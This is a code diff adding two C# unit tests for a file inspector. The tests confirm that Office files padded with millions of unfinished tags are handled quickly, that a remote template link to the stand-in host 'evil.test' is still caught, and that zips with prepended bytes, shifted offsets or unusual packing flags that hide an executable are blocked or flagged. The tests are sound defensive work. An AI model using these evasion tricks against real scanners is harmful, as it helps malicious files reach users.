@@ -244,6 +244,35 @@ public class FileInspectorTests(ITestOutputHelper output)
     }
 
     [Fact]
+    public async Task Endless_unfinished_tags_are_done_with_in_a_moment()
+    {
+        string Many(string s) => string.Concat(Enumerable.Repeat(s, 7_000_000 / s.Length));
+        var clock = System.Diagnostics.Stopwatch.StartNew();
+        Assert.Equal(FileVerdict.Careful, (await Look("a.docx", Samples.Office("word", ("word/_rels/document.xml.rels", Samples.T(Many("<Relationship ")))))).Verdict);
+        foreach (var s in new[] { "<w:instrText ", "<w:instrText>a", " instr=\"" }) await Look("a.docx", Samples.Office("word", ("word/footer1.xml", Samples.T(Many(s)))));
+        Assert.True(clock.Elapsed < TimeSpan.FromSeconds(20), $"{clock.Elapsed}");
+        // A real one after a long unfinished one is still found.
+        var after = Samples.T("<Relationship " + new string('x', 40_000) + Encoding.Latin1.GetString(Samples.Rels("attachedTemplate", "http://evil.test/a.dotm")));
+        Assert.Equal("remote-template", (await Look("a.docx", Samples.Office("word", ("word/_rels/settings.xml.rels", after)))).Code);
+    }
+
+    [Fact]
+    public async Task Bytes_before_a_zip_or_a_rare_way_of_packing_hide_nothing()
+    {
+        byte[] Shifted(byte[] zip)
+        {
+            var z = Samples.Edit(zip, (b, i) => BinaryPrimitives.WriteInt32LittleEndian(b.AsSpan(i + 42), BinaryPrimitives.ReadInt32LittleEndian(b.AsSpan(i + 42)) + 1));
+            BinaryPrimitives.WriteInt32LittleEndian(z.AsSpan(z.Length - 6), BinaryPrimitives.ReadInt32LittleEndian(z.AsSpan(z.Length - 6)) + 1); // where the list starts
+            return [(byte)'x', .. z];
+        }
+        Assert.Equal(FileVerdict.Blocked, (await Look("a.zip", Shifted(Samples.Zip(("setup.exe", Samples.Exe()))))).Verdict);
+        Assert.Equal(FileVerdict.Blocked, (await Look("notes.txt", Shifted(Samples.Zip(("setup.exe", Samples.Exe()))))).Verdict);
+        var rare = Samples.Edit(Samples.Zip(("inner.zip", Samples.Zip(("setup.exe", Samples.Exe())))), (b, i) => b[i + 10] = 9, (b, i) => b[i + 8] = 9);
+        Assert.Equal(FileVerdict.Careful, (await Look("a.zip", rare)).Verdict);
+        Assert.Equal(FileVerdict.Careful, (await Look("a.zip", Samples.Zip(("big.docm", new byte[17 << 20])))).Verdict);
+    }
+
+    [Fact]
     public async Task A_marker_across_two_windows_is_found()
     {
         foreach (var at in new[] { (1 << 20) - 5, (1 << 20) - 4096, 3 * (1 << 20) - 4096 * 2 - 3 })
